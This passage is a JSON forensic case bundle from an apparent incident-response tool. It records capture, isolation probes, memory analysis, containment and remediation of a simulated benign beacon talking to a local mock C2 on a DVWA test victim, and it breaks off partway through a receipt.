@@ -1,0 +1,4089 @@
+{
+  "schema": "virtax-twin.case-bundle/v1",
+  "schema_version": 1,
+  "bundle_id": "dvwa-beacon-1798592155",
+  "generated_at": "2026-12-30T10:00:43Z",
+  "generator": {
+    "name": "viewer/build.py",
+    "version": 1,
+    "source": {
+      "kind": "case_dir",
+      "path": "results/boxd/incident/inc-2",
+      "commit": "b3f94b4"
+    }
+  },
+  "case": {
+    "id": "dvwa-beacon-1798592155",
+    "title": "p1-victim — controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware",
+    "scenario": {
+      "id": "dvwa-beacon",
+      "label": "controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware",
+      "controlled": true,
+      "description": "controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware"
+    },
+    "created_at": "2026-12-30T00:55:55Z",
+    "completed_at": "2026-12-30T01:02:22Z",
+    "virtax_version": "0.1.26",
+    "twin_version": "0.1.0",
+    "host": {
+      "name": "twin-b",
+      "size": null,
+      "region": null
+    },
+    "victim": {
+      "name": "p1-victim",
+      "machine_id": "mch_f2803f3e902f7cb7a5de",
+      "ip": "10.64.0.3"
+    },
+    "mock_c2": {
+      "name": "p1-c2",
+      "machine_id": "mch_703568cfcdbe9bee80b0",
+      "ip": "10.64.0.2",
+      "port": 4444
+    },
+    "tools": [
+      {
+        "name": "virtax",
+        "version": "0.1.26",
+        "sha256": null,
+        "source": "case.open payload"
+      },
+      {
+        "name": "twin CLI",
+        "version": "0.1.0",
+        "sha256": null,
+        "source": "case.open payload"
+      },
+      {
+        "name": "avml",
+        "version": "0.21.0",
+        "sha256": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+        "source": "acquisition ledger payload"
+      },
+      {
+        "name": "Volatility 3",
+        "version": "2.28.2",
+        "sha256": "a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7",
+        "source": "analysis payload (sha256 is the ISF file hash)"
+      },
+      {
+        "name": "YARA",
+        "version": "not recorded",
+        "sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "source": "analysis payload (sha256 is the rules file hash)"
+      }
+    ],
+    "verdict": {
+      "overall": "pass",
+      "basis": "summary.json pass=True · verification state unanchored (anchor_absent)"
+    },
+    "caveats": [
+      "Controlled scenario (benign beacon, local mock C2, DVLA/benign fixtures) — never real malware or a real C2.",
+      "Analysis ran on the boxd host (twin-b), not an isolated analyst machine — recorded in analyst_location.",
+      "Acquisition dump is an AVML/LiME image of non-zero physical ranges acquired inside the fork; the point is retained as primary evidence (not a bit-exact image of the original at capture time).",
+      "Containment (`vx machine egress <machine> eth0 --none`) cuts outbound internet only; same-network peers stay reachable — egress rules are not lateral isolation.",
+      "YARA hits on patched memory are recorded as measured, not a pass gate: freed-page/slab copies can survive a warm reboot (after_reboot yara_rule_hits=1, pslist beacon rows=0).",
+      "No RFC 3161 external timestamp anchor in this case (checkpoint is signed but not externally timestamped): verification state is UNANCHORED, not VALID.",
+      "The ledger is tamper-evident, not tamper-proof: verification needs the public key pinned out-of-band and a signed checkpoint; key compromise and checkpoint-store compromise are out of scope."
+    ],
+    "labels": {
+      "scenario": "SIMULATED",
+      "evidence": "RECORDED",
+      "verification_in_page": "LIVE",
+      "not_run_stages": [
+        "coverage",
+        "cold-boot-proof",
+        "controls",
+        "anchor"
+      ]
+    }
+  },
+  "views": [
+    {
+      "view": "overview",
+      "label": "Overview",
+      "state": "RECORDED",
+      "reason": "Static case metadata, measured stages and claims reconstructed from sealed case artifacts."
+    },
+    {
+      "view": "dag",
+      "label": "DAG",
+      "state": "RECORDED",
+      "reason": "Original, point, forks, analyst, mock C2 and verification nodes are reconstructed from recorded receipts; mock C2 is SIMULATED; absent stages are NOT RUN."
+    },
+    {
+      "view": "timeline",
+      "label": "Timeline",
+      "state": "RECORDED",
+      "reason": "Events come from ledger timestamps and recorded guest/mock-C2 logs; no events are synthesized."
+    },
+    {
+      "view": "evidence",
+      "label": "Evidence",
+      "state": "RECORDED",
+      "reason": "Evidence IDs, hashes and relative paths are computed from the case artifacts at build time."
+    },
+    {
+      "view": "records",
+      "label": "Records",
+      "state": "RECORDED",
+      "reason": "Matched records and the first divergence are derived from recorded replay/mock-C2/isolation data; missing records are listed explicitly."
+    },
+    {
+      "view": "outcomes",
+      "label": "Outcomes",
+      "state": "RECORDED",
+      "reason": "Stage verdicts are derived from recorded payload fields; NOT RUN stages are shown as NOT RUN."
+    },
+    {
+      "view": "verify",
+      "label": "Verification",
+      "state": "LIVE",
+      "reason": "The in-page JavaScript verifier recomputes TCJ, hashes, Ed25519 signatures, Merkle root/inclusion and the RFC 3161 anchor in your browser now; the Python build-time result is RECORDED alongside it."
+    }
+  ],
+  "dag": {
+    "nodes": [
+      {
+        "id": "node:original",
+        "kind": "original",
+        "role": null,
+        "label": "p1-victim",
+        "subtitle": "victim machine · mch_f2803f3e902f7cb7a5de",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "10.64.0.3 · original untouched verified during remediation (pid, file hashes, HTTP 200)",
+        "stage_ids": [
+          "capture",
+          "containment",
+          "remediation"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:1",
+          "ev:receipt:stage-capture.json",
+          "ev:ledger:seq:6",
+          "ev:receipt:stage-contain.json",
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ],
+        "attrs": {
+          "machine_id": "mch_f2803f3e902f7cb7a5de",
+          "name": "p1-victim",
+          "ip": "10.64.0.3",
+          "victim_after_phase": null
+        }
+      },
+      {
+        "id": "node:point",
+        "kind": "point",
+        "role": null,
+        "label": "pnt_e2db69a6cb7fbf71d1cb",
+        "subtitle": "live point · ready · pinned []",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "capture pause 5 ms · point ready 2319 ms · pin wait 15156 ms · marker TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e",
+        "stage_ids": [
+          "capture"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:1",
+          "ev:receipt:stage-capture.json"
+        ],
+        "attrs": {
+          "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+          "capture_pause_ms": 5,
+          "point_ready_ms": 2319,
+          "pinned_wait_ms": 15156,
+          "marker_token": "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e"
+        }
+      },
+      {
+        "id": "node:fork-acquisition",
+        "kind": "fork",
+        "role": "acquisition",
+        "label": "acquisition fork · mch_fa0043969cce0d947ccd",
+        "subtitle": "mch_fa0043969cce0d947ccd · 10.64.0.4 · twin-acq-iso-1798592155 · eth0=none",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "fork start 207 ms · disk copy 15 ms · isolation: DNS FAIL, local OK HTTP/1.1 200 OK",
+        "stage_ids": [
+          "fork-acquisition",
+          "isolation-probe"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:2",
+          "ev:receipt:stage-fork.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_fa0043969cce0d947ccd",
+          "egress": "eth0=none",
+          "network": "twin-acq-iso-1798592155"
+        }
+      },
+      {
+        "id": "node:analyst",
+        "kind": "analyst",
+        "role": "analyst",
+        "label": "analyst · twin-b",
+        "subtitle": "Volatility 3 2.28.2 + YARA · ran on boxd host (not an isolated analyst machine)",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "ground truth match=True · wall 71711 ms · peak RSS 2107988 KiB · dump sha256 4f311005b6e0b4fa…",
+        "stage_ids": [
+          "analysis"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:4",
+          "ev:receipt:stage-analyze.json"
+        ],
+        "attrs": {
+          "analyst_machine_id": "twin-b",
+          "analyst_location": "boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine",
+          "ground_truth_match": true
+        }
+      },
+      {
+        "id": "node:mock-c2",
+        "kind": "mock_c2",
+        "role": "mock-c2",
+        "label": "mock C2 · p1-c2",
+        "subtitle": "mch_703568cfcdbe9bee80b0 · 10.64.0.2:4444 · benign local listener",
+        "state": "SIMULATED",
+        "status": "pass",
+        "detail": "Controlled scenario fixture: benign beacon protocol 'TWIN-BENIGN-BEACON v1' to a local mock listener. Never real malware, never a real C2.",
+        "stage_ids": [
+          "replay",
+          "containment",
+          "remediation"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json",
+          "ev:ledger:seq:6",
+          "ev:receipt:stage-contain.json",
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ],
+        "attrs": {
+          "machine_id": "mch_703568cfcdbe9bee80b0",
+          "ip": "10.64.0.2",
+          "port": 4444
+        }
+      },
+      {
+        "id": "node:replay-r1",
+        "kind": "branch",
+        "role": "r1",
+        "label": "R1 · isolated branch · r1",
+        "subtitle": "mch_67eb95f6a4ed80fcfdb6 · egress eth0=none · fresh network",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "0/3 answered (expected blocked) · fork 250 ms · guest ready 1621 ms",
+        "stage_ids": [
+          "replay"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_67eb95f6a4ed80fcfdb6",
+          "branch": "r1",
+          "attempts": 3,
+          "answered": 0
+        }
+      },
+      {
+        "id": "node:replay-r2",
+        "kind": "branch",
+        "role": "r2",
+        "label": "R2 · control branch · r2",
+        "subtitle": "mch_dbc4dda8d93d7fef407a · egress eth0=all · mock-C2 network",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "8/5 answered (control reaches mock C2) · fork 207 ms · guest ready 1473 ms",
+        "stage_ids": [
+          "replay"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_dbc4dda8d93d7fef407a",
+          "branch": "r2",
+          "attempts": 5,
+          "answered": 8
+        }
+      },
+      {
+        "id": "node:replay-r1b",
+        "kind": "branch",
+        "role": "r1b",
+        "label": "R1b · same-network probe · r1b",
+        "subtitle": "mch_29cb77760ae6b7bd227d · egress eth0=none · mock-C2 network",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "7/5 answered (egress none is not lateral isolation) · fork 188 ms · guest ready 1509 ms",
+        "stage_ids": [
+          "replay"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:5",
+          "ev:receipt:stage-replay.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_29cb77760ae6b7bd227d",
+          "branch": "r1b",
+          "attempts": 5,
+          "answered": 7
+        }
+      },
+      {
+        "id": "node:containment",
+        "kind": "control",
+        "role": "containment",
+        "label": "containment · egress cut",
+        "subtitle": "original eth0 all → none · flip 12 ms · restored=True",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "curl blocked_timeout · DNS nxdomain · original HTTP 200 still running · same-network peer reachable=True (outbound internet only, NOT lateral isolation)",
+        "stage_ids": [
+          "containment"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:6",
+          "ev:receipt:stage-contain.json"
+        ],
+        "attrs": {
+          "flip_ms": 12,
+          "egress_before": "all",
+          "egress_after": "none"
+        }
+      },
+      {
+        "id": "node:fix-twin",
+        "kind": "patched_twin",
+        "role": "fix",
+        "label": "patched twin (fix fork)",
+        "subtitle": "mch_cbbb41374fb3119c24b9 · 10.64.0.4 · fork 197 ms · egress eth0=none",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "patch: zero file blocks of /opt/beacon/beacon, /tmp/beacon, /var/log/twin-beacon.log, /tmp/persistence.sh; stop beacon; zero free memory (MemAvailable - 160 MiB); remove the files + /etc/cron.d/twin-beacon; drop_caches · patch sha256 996fb589f2bdf63a… · output: zeroed_bytes=1478225920 | after_patch_beacon= | after_patch_bin=no | after_patch_cron=no | after_patch_app=200",
+        "stage_ids": [
+          "remediation"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_cbbb41374fb3119c24b9",
+          "ip": "10.64.0.4"
+        }
+      },
+      {
+        "id": "node:proof-twin",
+        "kind": "patched_twin",
+        "role": "proof",
+        "label": "proof twin (from remediated point)",
+        "subtitle": "mch_ce1813d83804fd62b854 · 10.64.0.5 · fork 376 ms · point pnt_bd4e41ba8dadba529f2e",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "probe patched: beacon_absent_app_200 (pid=none bin=no cron=no app=200) · YARA proof requested=True · probe sha256 18d9dc42a39e195e…",
+        "stage_ids": [
+          "remediation"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_ce1813d83804fd62b854",
+          "remediated_point_id": "pnt_bd4e41ba8dadba529f2e"
+        }
+      },
+      {
+        "id": "node:unpatched-twin",
+        "kind": "fork",
+        "role": "unpatched",
+        "label": "unpatched rollback twin",
+        "subtitle": "mch_8008219e53e6f53bcfb2 · 10.64.0.6 · fork 202 ms · from original point",
+        "state": "RECORDED",
+        "status": "pass",
+        "detail": "probe unpatched: beacon_present_app_200 (pid=13461 bin=yes cron=yes app=200) · rollback_ok=True · original_untouched=True",
+        "stage_ids": [
+          "remediation"
+        ],
+        "evidence_ids": [
+          "ev:ledger:seq:7",
+          "ev:receipt:stage-remediate.json"
+        ],
+        "attrs": {
+          "twin_id": "mch_8008219e53e6f53bcfb2"
+        }
+      },
+      {
+        "id": "node:cold-boot-twin",
+        "kind": "cold_boot_twin",
+        "role": "cold-boot",
+        "label": "cold-boot proof twin",
+        "subtitle": "NOT RUN in this case",
+        "state": "NOT RUN",
+        "status": "not-run",
+        "detail": "cold-boot clean-memory proof not recorded (warm-reboot diagnostic only, or proof not requested / not run)",
+        "stage_ids": [],
+        "evidence_ids": [],
+        "attrs": {}
+      },
+      {
+        "id": "node:ledger",
+        "kind": "ledger",
+        "role": "ledger",
+        "label": "evidence ledger + checkpoint + anchor",
+        "subtitle": "8 entries · checkpoint tree_size 8 · verify state UNANCHORED (anchor_absent)",
+        "state": "RECORDED",
+        "status": "inconclusive",
+        "detail": "head 9b1c05f739ad8893… · root e6ab5adeb4f2722e… · key fp ec397a6b30e4c65f · anchor ABSENT (unanchored)",
+        "stage_ids": [
+          "self-checks",
+          "anchor"
+        ],
+        "evidence_ids": [
+          "ev:file:tamper/ledger-tampered.jsonl",
+          "ev:file:tamper/ledger-truncated.jsonl",
+          "ev:checkpoint",
+          "ev:pubkey"
+        ],
+        "attrs": {
+          "entries": 8,
+          "state": "unanchored",
+          "reason_code": "anchor_absent"
+        }
+      }
+    ],
+    "edges": [
+      {
+        "id": "edge:capture",
+        "from": "node:original",
+        "to": "node:point",
+        "kind": "capture",
+        "label": "capture · pause 5 ms · ready 2319 ms",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:1"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:fork-acq",
+        "from": "node:point",
+        "to": "node:fork-acquisition",
+        "kind": "fork",
+        "label": "fork on fresh network · eth0=none · 207 ms",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:2"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:acquire",
+        "from": "node:fork-acquisition",
+        "to": "node:analyst",
+        "kind": "acquire",
+        "label": "AVML 0.21.0 · 48441 ms · dump 4f311005b6e0…",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:3",
+          "ev:dump-metadata"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:replay-r1",
+        "from": "node:point",
+        "to": "node:replay-r1",
+        "kind": "replay",
+        "label": "replay R1 · egress none · 0/3 answered",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:5"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:replay-r1-c2",
+        "from": "node:replay-r1",
+        "to": "node:mock-c2",
+        "kind": "beacon",
+        "label": "R1 attempts blocked (0/3)",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [],
+        "style": "dashed"
+      },
+      {
+        "id": "edge:replay-r2",
+        "from": "node:point",
+        "to": "node:replay-r2",
+        "kind": "replay",
+        "label": "replay R2 · egress all · 8/5 answered",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:5"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:replay-r2-c2",
+        "from": "node:replay-r2",
+        "to": "node:mock-c2",
+        "kind": "beacon",
+        "label": "mock C2 ACK lines: 8",
+        "status": "pass",
+        "state": "SIMULATED",
+        "evidence_ids": [],
+        "style": "solid"
+      },
+      {
+        "id": "edge:replay-r1b",
+        "from": "node:point",
+        "to": "node:replay-r1b",
+        "kind": "replay",
+        "label": "replay R1b · egress none on mock-C2 net · 7/5 answered",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:5"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:replay-r1b-c2",
+        "from": "node:replay-r1b",
+        "to": "node:mock-c2",
+        "kind": "beacon",
+        "label": "mock C2 ACK lines: 7 (same network)",
+        "status": "pass",
+        "state": "SIMULATED",
+        "evidence_ids": [],
+        "style": "solid"
+      },
+      {
+        "id": "edge:contain",
+        "from": "node:original",
+        "to": "node:containment",
+        "kind": "contain",
+        "label": "egress → none · 12 ms · outbound only",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:6"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:patch",
+        "from": "node:point",
+        "to": "node:fix-twin",
+        "kind": "patch",
+        "label": "patch in twin only · sha 996fb589f2bd…",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:7"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:proof",
+        "from": "node:fix-twin",
+        "to": "node:proof-twin",
+        "kind": "capture+probe",
+        "label": "patched probe: beacon_absent_app_200",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:7"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:rollback",
+        "from": "node:point",
+        "to": "node:unpatched-twin",
+        "kind": "rollback",
+        "label": "unpatched twin: beacon_present_app_200",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [
+          "ev:ledger:seq:7"
+        ],
+        "style": "solid"
+      },
+      {
+        "id": "edge:cold-boot",
+        "from": "node:fix-twin",
+        "to": "node:cold-boot-twin",
+        "kind": "cold-boot",
+        "label": "cold-boot proof not run",
+        "status": "not-run",
+        "state": "NOT RUN",
+        "evidence_ids": [],
+        "style": "dashed"
+      },
+      {
+        "id": "edge:seal-analyst",
+        "from": "node:analyst",
+        "to": "node:ledger",
+        "kind": "seal",
+        "label": "sealed in ledger",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [],
+        "style": "dotted"
+      },
+      {
+        "id": "edge:seal-containment",
+        "from": "node:containment",
+        "to": "node:ledger",
+        "kind": "seal",
+        "label": "sealed in ledger",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [],
+        "style": "dotted"
+      },
+      {
+        "id": "edge:seal-proof-twin",
+        "from": "node:proof-twin",
+        "to": "node:ledger",
+        "kind": "seal",
+        "label": "sealed in ledger",
+        "status": "pass",
+        "state": "RECORDED",
+        "evidence_ids": [],
+        "style": "dotted"
+      }
+    ]
+  },
+  "stages": [
+    {
+      "id": "capture",
+      "kind": "point.captured",
+      "title": "Capture point from live original",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "pause 5 ms · point ready 2319 ms · pin wait 15156 ms",
+      "seq": 1,
+      "ledger_entry_hash": "febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb",
+      "ledger_payload_hash": "7f96d23d1b9f6dbe80000991f76e411c8e076173dd980c10b166ed67bf97bc3f",
+      "timestamp": "2026-12-30T00:56:13Z",
+      "evidence_ids": [
+        "ev:ledger:seq:1",
+        "ev:receipt:stage-capture.json"
+      ],
+      "timings": {
+        "capture_pause_ms": 5,
+        "point_ready_ms": 2319,
+        "pin_wait_ms": 15156,
+        "point_wait_call_ms": 2313
+      },
+      "metrics": [
+        {
+          "label": "Capture pause",
+          "value": 5,
+          "unit": "ms"
+        },
+        {
+          "label": "Point ready",
+          "value": 2319,
+          "unit": "ms"
+        },
+        {
+          "label": "Point pin wait",
+          "value": 15156,
+          "unit": "ms"
+        },
+        {
+          "label": "Point wait call",
+          "value": 2313,
+          "unit": "ms"
+        },
+        {
+          "label": "Point id",
+          "value": "pnt_e2db69a6cb7fbf71d1cb",
+          "unit": ""
+        },
+        {
+          "label": "Marker occurrences token",
+          "value": "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e",
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "point_ready",
+          "label": "Point ready",
+          "status": "pass",
+          "detail": "ready=True · point_ready_ms=2319"
+        },
+        {
+          "id": "provenance_marker",
+          "label": "Provenance marker planted + readback",
+          "status": "pass",
+          "detail": "marker_planted=True · readback_ok=True · token TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e"
+        },
+        {
+          "id": "held_guard",
+          "label": "#2966 held.json guard",
+          "status": "pass",
+          "detail": "checked=True · target_unsure=False · region_collisions=0 · machines=2"
+        },
+        {
+          "id": "pin_wait",
+          "label": "Point pin wait measured",
+          "status": "pass",
+          "detail": "pinned_wait_ms=15156"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-capture.json",
+        "sha256": "35c284db1b7dafe5997364a24e93e813e43c4054e672e513e84ed821976543f0",
+        "bytes": 2154
+      },
+      "receipt": {
+        "capture_pause_ms": 5,
+        "disks": [
+          {
+            "disk": "dsk_aa633baa2ea951b8ee40",
+            "name": "boot"
+          },
+          {
+            "disk": "dsk_183e5fbe417568365cd2",
+            "name": "seed"
+          }
+        ],
+        "event_anchor": {
+          "events_seen": 9,
+          "first_at": 6942,
+          "last_at": 6960,
+          "last_what": "changed",
+          "source": "vx cluster events --json"
+        },
+        "guard": {
+          "held_guard": {
+            "checked": true,
+            "machines": 2,
+            "path": "/var/lib/virtax/worker/held.json",
+            "region_collisions": 0,
+            "target_regions": 1,
+            "target_unsure": false
+          },
+          "host_module_reloads": 0,
+          "one_marked_machine_per_worker": true,
+          "other_marked_running": [],
+          "running_machines": 2
+        },
+        "guest_transport": "ssh",
+        "made": "2026-12-30T00:55:55.713721618Z",
+        "marker_file": "/dev/shm/twin-provenance-TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e",
+        "marker_pid": 16051,
+        "marker_planted": true,
+        "marker_readback_ok": true,
+        "marker_token": "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e",
+        "name": "incident-1798592155",
+        "of_machine": "mch_f2803f3e902f7cb7a5de",
+        "pinned": {
+          "on": [],
+          "waiting": "worker-0 is fetching it",
+          "workers": 1
+        },
+        "pinned_wait_ms": 15156,
+        "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+        "point_ready_ms": 2319,
+        "point_wait_call_ms": 2313,
+        "ready": true,
+        "shape": {
+          "cpus": 2,
+          "devices": [
+            {
+              "disk": "dsk_1a0ef973e5e2e5919c37",
+              "kind": "block",
+              "name": "boot"
+            },
+            {
+              "disk": "dsk_6552d45c9d1e6b5c2fcc",
+              "kind": "block",
+              "name": "seed"
+            },
+            {
+              "address": "10.64.0.3",
+              "egress": true,
+              "kind": "net",
+              "name": "eth0",
+              "names": [],
+              "network": "net_ac8aa2ccad3936ac84b9"
+            }
+          ],
+          "kind": "efi",
+          "memory": 2147483648,
+          "most": {
+            "cpus": 2,
+            "memory": 2147483648
+          }
+        },
+        "worker": "worker-0"
+      }
+    },
+    {
+      "id": "fork-acquisition",
+      "kind": "fork.created",
+      "title": "Fork acquisition twin (fresh network, egress none)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "fork start 207 ms · disk copy 15 ms · eth0=none",
+      "seq": 2,
+      "ledger_entry_hash": "46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+      "ledger_payload_hash": "3a36a16b75d57a4f37ae25065f49609798f8ceca2ad018320ced9b521986e4bd",
+      "timestamp": "2026-12-30T00:56:24Z",
+      "evidence_ids": [
+        "ev:ledger:seq:2",
+        "ev:receipt:stage-fork.json"
+      ],
+      "timings": {
+        "fork_start_ms": 207,
+        "disk_copy_ms": 15,
+        "guest_ready_ms": 1542
+      },
+      "metrics": [
+        {
+          "label": "Fork start",
+          "value": 207,
+          "unit": "ms"
+        },
+        {
+          "label": "Disk copy",
+          "value": 15,
+          "unit": "ms"
+        },
+        {
+          "label": "Guest ready",
+          "value": 1542,
+          "unit": "ms"
+        },
+        {
+          "label": "Fork id",
+          "value": "mch_fa0043969cce0d947ccd",
+          "unit": ""
+        },
+        {
+          "label": "Network",
+          "value": "twin-acq-iso-1798592155",
+          "unit": ""
+        },
+        {
+          "label": "Address",
+          "value": "10.64.0.4",
+          "unit": ""
+        },
+        {
+          "label": "Egress",
+          "value": "eth0=none",
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "egress",
+          "label": "Egress rule",
+          "status": "pass",
+          "detail": "egress=eth0=none · allow_non_none=False"
+        },
+        {
+          "id": "dns",
+          "label": "External DNS probe",
+          "status": "pass",
+          "detail": "dns_example_com=FAIL (expected FAIL)"
+        },
+        {
+          "id": "tcp_1_1_1_1_80",
+          "label": "TCP 1.1.1.1:80",
+          "status": "pass",
+          "detail": "tcp_1.1.1.1:80=FAIL (expected FAIL)"
+        },
+        {
+          "id": "tcp_1_1_1_1_443",
+          "label": "TCP 1.1.1.1:443",
+          "status": "pass",
+          "detail": "tcp_1.1.1.1:443=FAIL (expected FAIL)"
+        },
+        {
+          "id": "local_service",
+          "label": "Local carried-over service",
+          "status": "pass",
+          "detail": "local_service=OK HTTP/1.1 200 OK"
+        },
+        {
+          "id": "peer_10_64_0_2_4444",
+          "label": "Peer probe peer_10.64.0.2:4444",
+          "status": "pass",
+          "detail": "peer_10.64.0.2:4444=FAIL"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-fork.json",
+        "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+        "bytes": 1233
+      },
+      "receipt": {
+        "address": "10.64.0.4",
+        "allow_non_none": false,
+        "boot_disk_id": "dsk_aa633baa2ea951b8ee40",
+        "control_plane_eth0_egress": false,
+        "disk_copy_id": "dsk_41233ace1de0bfbf7daa",
+        "disk_copy_ids": {
+          "boot": "dsk_41233ace1de0bfbf7daa",
+          "seed": "dsk_b9038b7f12598ec9ebbe"
+        },
+        "disk_copy_ms": 15,
+        "egress": "eth0=none",
+        "event_anchor": {
+          "events_seen": 5,
+          "first_at": 6963,
+          "last_at": 6968,
+          "last_what": "changed",
+          "source": "vx cluster events --json"
+        },
+        "guest_ready_ms": 1542,
+        "guest_transport": "ssh",
+        "isolation_checks": {
+          "dns_example_com": "FAIL",
+          "local_service": "OK HTTP/1.1 200 OK",
+          "peer_10.64.0.2:4444": "FAIL",
+          "tcp_1.1.1.1:443": "FAIL",
+          "tcp_1.1.1.1:80": "FAIL"
+        },
+        "network_created": true,
+        "network_id": "net_4e31e108eeeb73895882",
+        "network_name": "twin-acq-iso-1798592155",
+        "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+        "start_latency_ms": 207,
+        "twin_id": "mch_fa0043969cce0d947ccd",
+        "worker": "worker-0"
+      }
+    },
+    {
+      "id": "isolation-probe",
+      "kind": "fork.created#isolation_checks",
+      "title": "Isolation probes on acquisition fork",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "5/5 probes as expected on fresh network with egress none",
+      "seq": 2,
+      "ledger_entry_hash": "46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+      "ledger_payload_hash": "3a36a16b75d57a4f37ae25065f49609798f8ceca2ad018320ced9b521986e4bd",
+      "timestamp": "2026-12-30T00:56:24Z",
+      "evidence_ids": [
+        "ev:ledger:seq:2",
+        "ev:receipt:stage-fork.json"
+      ],
+      "timings": {},
+      "metrics": [
+        {
+          "label": "Probes passed",
+          "value": "5/5",
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "dns_example_com",
+          "label": "Probe dns_example_com",
+          "status": "pass",
+          "detail": "dns_example_com = FAIL"
+        },
+        {
+          "id": "local_service",
+          "label": "Probe local_service",
+          "status": "pass",
+          "detail": "local_service = OK HTTP/1.1 200 OK"
+        },
+        {
+          "id": "peer_10_64_0_2_4444",
+          "label": "Probe peer_10.64.0.2:4444",
+          "status": "pass",
+          "detail": "peer_10.64.0.2:4444 = FAIL"
+        },
+        {
+          "id": "tcp_1_1_1_1_443",
+          "label": "Probe tcp_1.1.1.1:443",
+          "status": "pass",
+          "detail": "tcp_1.1.1.1:443 = FAIL"
+        },
+        {
+          "id": "tcp_1_1_1_1_80",
+          "label": "Probe tcp_1.1.1.1:80",
+          "status": "pass",
+          "detail": "tcp_1.1.1.1:80 = FAIL"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-fork.json",
+        "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+        "bytes": 1233
+      },
+      "receipt": {
+        "dns_example_com": "FAIL",
